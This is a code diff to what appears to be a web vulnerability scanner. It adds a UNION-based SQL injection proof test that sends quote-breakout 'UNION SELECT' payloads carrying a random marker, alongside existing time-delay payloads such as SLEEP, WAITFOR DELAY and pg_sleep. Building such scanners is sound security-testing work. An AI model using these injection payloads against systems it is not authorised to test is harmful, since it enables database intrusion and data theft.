@@ -8,6 +8,12 @@ successful one. Text that is searched, echoed or rejected fails one of the three
 
 FK-INJ002 is capped at "likely": an error from the database shows the input
 reached a query, not that the query can be changed.
+
+FK-INJ004 proves it by a UNION: a random marker selected as a row of its own
+comes back in the answer. The control sends the same marker on its own and must
+not see it reflected, so an application that merely echoes the search term does
+not pass. A marker is counted only on a successful (2xx) answer, so an error page
+that repeats the request cannot stand in for the marker.
 """
 
 from __future__ import annotations
@@ -33,6 +39,20 @@ PAIRS = tuple(
     )
 )
 BREAKERS = allow(CLS, "'", '"', "')")
+# UNION proof: break out of the quoted (and possibly parenthesised) value, select a marker
+# row, and comment the rest. The marker sits in every column, so the column whose type the
+# database accepts carries it; the number of columns must match, so each count is tried.
+_UNION_BREAKERS = ("'", "')", "'))", '"', '")', '"))')
+MAX_UNION_COLS = 12
+_UNION_COL = "'{m}'"
+UNIONS = allow(
+    CLS,
+    *[
+        f"{brk} UNION SELECT " + ",".join([_UNION_COL] * n) + "-- "
+        for brk in _UNION_BREAKERS
+        for n in range(1, MAX_UNION_COLS + 1)
+    ],
+)
 DELAYS = allow(
     CLS, "' OR SLEEP({n})-- ", "'; WAITFOR DELAY '0:0:{n}'-- ", "' OR pg_sleep({n}) IS NULL-- ",
     " OR SLEEP({n})", "'||(SELECT pg_sleep({n}))||'",
@@ -158,9 +178,58 @@ def _delay(cand: Candidate, env: Env) -> ProofTest:
     )  # fmt: skip
 
 
+@dataclass
+class _Union:
+    cand: Candidate
+    env: Env
+    marker: str = field(default_factory=lambda: "fkx" + secrets.token_hex(6))
+    nothing: str = field(default_factory=lambda: f"zz{secrets.token_hex(3)}")
+    chosen: str | None = None
+
+    async def _ask(self, label: str, value: str):
+        resp, step, _ = await self.env.inj.send(label, self.cand.request(value))
+        return resp, step
+
+    async def baseline(self) -> Run:
+        resp, step = await self._ask("baseline", self.cand.honest)
+        return Run([step], ok=resp is not None and is_real_success(resp), why=NO_ANSWER)
+
+    async def control(self) -> Run:
+        # The marker alone must not come back; an application that echoes the search term would.
+        resp, step = await self._ask("control", self.marker)
+        reflected = resp is not None and self.marker in (resp.text or "")
+        return Run(
+            [step],
+            verdict=Verdict(reflected, "marker", "the marker was echoed without a query" if reflected
+                            else "the marker alone did not come back"),
+        )  # fmt: skip
+
+    async def attack(self) -> Run:
+        steps: list = []
+        for template in [self.chosen] if self.chosen else UNIONS:
+            value = self.nothing + fill(CLS, template, m=self.marker)
+            resp, step = await self._ask("attack", value)
+            steps.append(step)
+            if resp is not None and is_real_success(resp) and self.marker in (resp.text or ""):
+                self.chosen = template
+                return Run(steps, verdict=Verdict(True, "marker", "a UNION row carried the marker into the answer"))
+        return Run(steps, verdict=Verdict(False, "marker", "no UNION returned the marker"))
+
+
+def _union(cand: Candidate, env: Env) -> ProofTest:
+    state = _Union(cand, env)
+    return ProofTest(
+        test_id="FK-INJ004", title=f"SQL injection (UNION) in '{cand.name}'", cwe=CWE, severity="critical",
+        target=cand.template, method=cand.method, baseline=state.baseline, control=state.control,
+        attack=state.attack,
+        description=(f"The input '{cand.name}' is put into a database query as text. A UNION that selects a "
+                     "random marker returned that marker in the answer, and the marker sent on its own did not."),
+    )  # fmt: skip
+
+
 def applies(cand: Candidate) -> bool:
     return True
 
 
 def build(cand: Candidate, env: Env) -> list[ProofTest]:
-    return [_boolean(cand, env), _error(cand, env), _delay(cand, env)]
+    return [_boolean(cand, env), _union(cand, env), _error(cand, env), _delay(cand, env)]
